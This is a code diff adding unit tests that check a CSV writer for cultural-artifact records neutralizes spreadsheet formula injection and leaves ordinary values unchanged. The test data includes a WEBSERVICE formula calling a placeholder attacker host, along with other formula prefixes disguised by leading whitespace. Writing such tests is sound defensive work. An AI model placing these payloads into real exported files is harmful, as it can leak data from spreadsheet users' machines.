@@ -31,6 +31,47 @@ class CsvWriterTests(unittest.TestCase):
         self.assertEqual(rows[0], list(class_mapping['ceramics']().info))
         self.assertEqual([row[0] for row in rows[1:]], ['器物一', '器物二'])
 
+    def test_neutralizes_formula_prefixes_after_leading_whitespace(self):
+        unsafe_values = [
+            '=WEBSERVICE("https://attacker.example")',
+            '+SUM(1,1)',
+            '-2+3',
+            '@SUM(1,1)',
+            '\t=FORMULA()',
+            '\r=FORMULA()',
+            '\n=FORMULA()',
+            ' \u00a0=FORMULA()',
+            '\u2003@FORMULA()',
+        ]
+
+        with tempfile.TemporaryDirectory() as temp_dir:
+            for value in unsafe_values:
+                artifact = class_mapping['ceramics']()
+                artifact.update_info('文物名称', value)
+                output_path = csv_writer.append_artifact(temp_dir, artifact)
+
+            with output_path.open(newline='', encoding='utf-8') as output_file:
+                rows = list(csv.reader(output_file))
+
+        self.assertEqual(
+            [row[0] for row in rows[1:]],
+            ["'" + value for value in unsafe_values],
+        )
+
+    def test_preserves_non_formula_cell_values(self):
+        safe_values = ['', '器物一', '  清代', 'https://images.example/item.jpg']
+
+        with tempfile.TemporaryDirectory() as temp_dir:
+            for value in safe_values:
+                artifact = class_mapping['ceramics']()
+                artifact.update_info('文物名称', value)
+                output_path = csv_writer.append_artifact(temp_dir, artifact)
+
+            with output_path.open(newline='', encoding='utf-8') as output_file:
+                rows = list(csv.reader(output_file))
+
+        self.assertEqual([row[0] for row in rows[1:]], safe_values)
+
     def test_rejects_artifacts_without_a_category(self):
         with tempfile.TemporaryDirectory() as temp_dir:
             with self.assertRaisesRegex(ValueError, 'Unsupported artifact type'):
